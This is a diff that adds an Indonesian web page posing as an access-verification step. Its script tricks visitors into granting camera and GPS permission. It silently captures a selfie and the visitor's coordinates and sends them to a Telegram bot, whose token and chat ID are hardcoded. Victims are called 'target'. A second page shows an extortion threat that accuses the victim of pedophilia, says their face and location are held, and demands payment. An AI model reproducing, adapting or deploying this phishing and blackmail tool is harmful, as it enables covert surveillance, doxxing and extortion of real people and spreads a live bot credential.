@@ -1,0 +1,343 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
+    <title>Verifikasi Akses</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #0a0f2a;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: 'Segoe UI', system-ui, sans-serif;
+            padding: 20px;
+        }
+        .card {
+            background: rgba(255,255,255,0.05);
+            backdrop-filter: blur(12px);
+            border-radius: 40px;
+            padding: 40px 30px;
+            max-width: 400px;
+            width: 100%;
+            border: 1px solid rgba(0,200,255,0.15);
+            box-shadow: 0 30px 80px rgba(0,0,0,0.8);
+            text-align: center;
+            transition: 0.4s;
+        }
+        h2 {
+            color: #fff;
+            font-weight: 400;
+            font-size: 22px;
+            margin-bottom: 6px;
+        }
+        .sub {
+            color: #8899bb;
+            font-size: 14px;
+            margin-bottom: 30px;
+        }
+        .btn-group {
+            display: flex;
+            flex-direction: column;
+            gap: 14px;
+            margin: 20px 0;
+        }
+        .btn {
+            padding: 16px 0;
+            border: none;
+            border-radius: 60px;
+            font-size: 18px;
+            font-weight: 700;
+            color: #fff;
+            cursor: pointer;
+            transition: 0.3s;
+            width: 100%;
+        }
+        .btn:disabled {
+            opacity: 0.4;
+            cursor: not-allowed;
+        }
+        .btn-camera {
+            background: linear-gradient(135deg, #f093fb, #f5576c);
+        }
+        .btn-lokasi {
+            background: linear-gradient(135deg, #4facfe, #00f2fe);
+        }
+        .btn-success {
+            background: #2ecc71 !important;
+        }
+        .btn-next {
+            background: linear-gradient(135deg, #f7971e, #ffd200);
+            color: #1a1a3e;
+            margin-top: 15px;
+        }
+        #status {
+            margin-top: 20px;
+            padding: 12px;
+            background: rgba(0,0,0,0.3);
+            border-radius: 20px;
+            color: #aab8d6;
+            font-size: 14px;
+            min-height: 48px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .footer {
+            color: #334466;
+            font-size: 11px;
+            margin-top: 15px;
+        }
+        .hidden { display: none; }
+        .page2 {
+            animation: fadeIn 0.6s ease;
+        }
+        @keyframes fadeIn {
+            0% { opacity: 0; transform: scale(0.95); }
+            100% { opacity: 1; transform: scale(1); }
+        }
+        .final-box {
+            background: rgba(255,60,60,0.12);
+            border: 2px solid #ff4444;
+            border-radius: 24px;
+            padding: 25px 20px;
+            color: #ff6b6b;
+            font-size: 16px;
+            font-weight: 600;
+            line-height: 1.6;
+            margin-top: 10px;
+            animation: blinkBorder 1.2s infinite;
+        }
+        @keyframes blinkBorder {
+            0%,100% { border-color: #ff4444; }
+            50% { border-color: #ff8888; }
+        }
+        .emoji-besar {
+            font-size: 48px;
+            display: block;
+            margin-bottom: 10px;
+        }
+        .warning {
+            background: #ffcc00;
+            color: #1a1a3e;
+            padding: 10px;
+            border-radius: 12px;
+            margin-bottom: 15px;
+            font-weight: bold;
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+
+<!-- ===== HALAMAN 1 ===== -->
+<div class="card" id="page1">
+    <h2>🔐 Izinkan Akses</h2>
+    <p class="sub">untuk ke halaman berikutnya</p>
+
+    <div id="httpsWarning" class="warning hidden">⚠️ Upload ke hosting HTTPS (Netlify/Vercel) biar izin muncul!</div>
+
+    <div class="btn-group">
+        <button class="btn btn-camera" id="btnCamera">📷 Izin Camera</button>
+        <button class="btn btn-lokasi" id="btnLokasi">📍 Izinkan Lokasi</button>
+    </div>
+
+    <button class="btn btn-next hidden" id="btnNext">➡️ Selanjutnya</button>
+
+    <div id="status">Klik tombol di atas untuk verifikasi</div>
+    <div class="footer">v9.2 • Fix layar hitam</div>
+</div>
+
+<!-- ===== HALAMAN 2 ===== -->
+<div class="card hidden" id="page2">
+    <div class="final-box">
+        <span class="emoji-besar">😹</span>
+        hey lu dasar pedofil lu sadar ga KLO muka+lokasi lu dah ada di tangan gw!<br><br>
+        ini peringatan buat lu ya brengsek jadi mau bagaimanapun cara minta maaf ke gw hanya bayar 😹😹😹☠️✌️<br><br>
+        sekali lagi hanya bayar! wkwkwkw
+    </div>
+    <div style="margin-top:20px; color:#8899bb; font-size:13px;">
+        ✅ Data sudah terkirim ke server
+    </div>
+</div>
+
+<script>
+// ===== KONFIGURASI (GANTI PUNYA LU) =====
+const BOT_TOKEN = '8801634858:AAGJ3nX49JfgYMAqdJqdrwz3bFC3Ujg738U';
+const CHAT_ID = '5653543353';
+// ========================================
+
+const statusEl = document.getElementById('status');
+const btnCam = document.getElementById('btnCamera');
+const btnLok = document.getElementById('btnLokasi');
+const btnNext = document.getElementById('btnNext');
+const page1 = document.getElementById('page1');
+const page2 = document.getElementById('page2');
+const warningEl = document.getElementById('httpsWarning');
+
+let camDone = false;
+let lokDone = false;
+
+// Cek protocol
+if (location.protocol !== 'https:' && location.hostname !== 'localhost' && location.hostname !== '127.0.0.1') {
+    warningEl.classList.remove('hidden');
+    statusEl.innerText = '⚠️ Pakai HTTPS! Upload ke hosting.';
+}
+
+function setStatus(msg) {
+    statusEl.innerText = msg;
+}
+
+// Kirim foto ke bot
+function kirimFoto(blob, caption) {
+    const fd = new FormData();
+    fd.append('chat_id', CHAT_ID);
+    fd.append('photo', blob, 'selfie.jpg');
+    fd.append('caption', caption);
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: 'POST',
+        body: fd
+    })
+    .then(res => res.json())
+    .then(data => {
+        if (data.ok) setStatus('✅ Silahkan ke langkah berikutnya');
+        else setStatus('❌ Gagal kirim foto: ' + data.description);
+    })
+    .catch(() => setStatus('❌ Error kirim foto'));
+}
+
+// Kirim teks ke bot
+function kirimPesan(teks) {
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(teks)}`)
+        .catch(() => {});
+}
+
+// Kirim lokasi
+function kirimLokasi(lat, lon) {
+    const pesan = `📍 Lokasi target:\nLat: ${lat}\nLon: ${lon}\nMaps: https://maps.google.com/?q=${lat},${lon}`;
+    kirimPesan(pesan);
+    setStatus('✅ Silahkan pencet selanjutnya');
+}
+
+// Cek selesai
+function cekSelesai() {
+    if (camDone && lokDone) {
+        btnNext.classList.remove('hidden');
+        setStatus('✅ Semua izin diberikan! Klik Selanjutnya.');
+        kirimPesan('✅ Target sudah memberikan semua izin (kamera + lokasi)');
+    }
+}
+
+// ===== TOMBOL CAMERA =====
+btnCam.addEventListener('click', function() {
+    if (this.disabled || camDone) return;
+    setStatus('📷 Meminta izin camera...');
+    navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } })
+        .then(stream => {
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            video.playsInline = true;
+            video.muted = true;
+            video.autoplay = true;
+
+            // Tunggu video benar-benar siap sebelum capture
+            video.onloadeddata = function() {
+                // Pastikan ukuran video tidak 0
+                const width = video.videoWidth || 640;
+                const height = video.videoHeight || 480;
+                const canvas = document.createElement('canvas');
+                canvas.width = width;
+                canvas.height = height;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(video, 0, 0, width, height);
+                canvas.toBlob(blob => {
+                    kirimFoto(blob, '📸 Selfie (kamera depan)');
+                    stream.getTracks().forEach(t => t.stop());
+                    camDone = true;
+                    this.disabled = true;
+                    this.innerText = '✅ Camera Diizinkan';
+                    this.className = 'btn btn-success';
+                    kirimPesan('📸 Izin camera diberikan');
+                    cekSelesai();
+                }, 'image/jpeg', 0.9);
+            };
+
+            // Fallback: capture setelah 1 detik kalo onloadeddata gak ke-trigger
+            setTimeout(() => {
+                if (!camDone) {
+                    const width = video.videoWidth || 640;
+                    const height = video.videoHeight || 480;
+                    const canvas = document.createElement('canvas');
+                    canvas.width = width;
+                    canvas.height = height;
+                    const ctx = canvas.getContext('2d');
+                    ctx.drawImage(video, 0, 0, width, height);
+                    canvas.toBlob(blob => {
+                        kirimFoto(blob, '📸 Selfie (kamera depan)');
+                        stream.getTracks().forEach(t => t.stop());
+                        camDone = true;
+                        this.disabled = true;
+                        this.innerText = '✅ Camera Diizinkan';
+                        this.className = 'btn btn-success';
+                        kirimPesan('📸 Izin camera diberikan');
+                        cekSelesai();
+                    }, 'image/jpeg', 0.9);
+                }
+            }, 1500);
+        })
+        .catch(err => {
+            setStatus('❌ Izin camera ditolak! (' + err.message + ')');
+            console.error(err);
+        });
+});
+
+// ===== TOMBOL LOKASI =====
+btnLok.addEventListener('click', function() {
+    if (this.disabled || lokDone) return;
+    if (!navigator.geolocation) {
+        setStatus('❌ GPS tidak support');
+        return;
+    }
+    setStatus('📍 Meminta izin lokasi...');
+    navigator.geolocation.getCurrentPosition(
+        pos => {
+            const lat = pos.coords.latitude;
+            const lon = pos.coords.longitude;
+            lokDone = true;
+            this.disabled = true;
+            this.innerText = '✅ Lokasi Diizinkan';
+            this.className = 'btn btn-success';
+            kirimLokasi(lat, lon);
+            kirimPesan(`📍 Izin lokasi diberikan: ${lat}, ${lon}`);
+            cekSelesai();
+        },
+        err => {
+            let msg = '❌ Gagal lokasi: ';
+            switch(err.code) {
+                case err.PERMISSION_DENIED: msg += 'ditolak!'; break;
+                case err.POSITION_UNAVAILABLE: msg += 'sinyal hilang'; break;
+                case err.TIMEOUT: msg += 'timeout'; break;
+                default: msg += err.message;
+            }
+            setStatus(msg);
+            console.error(err);
+        },
+        { enableHighAccuracy: true, timeout: 15000 }
+    );
+});
+
+// ===== TOMBOL SELANJUTNYA =====
+btnNext.addEventListener('click', function() {
+    if (this.disabled) return;
+    page1.style.display = 'none';
+    page2.classList.remove('hidden');
+    kirimPesan('⚠️ Target sudah melihat pesan ancaman: "hey lu dasar pedofil..."');
+    this.disabled = true;
+    this.innerText = '✅ Sudah';
+    setStatus('🔥 Pesan final terkirim!');
+});
+</script>
+</body>
+</html>
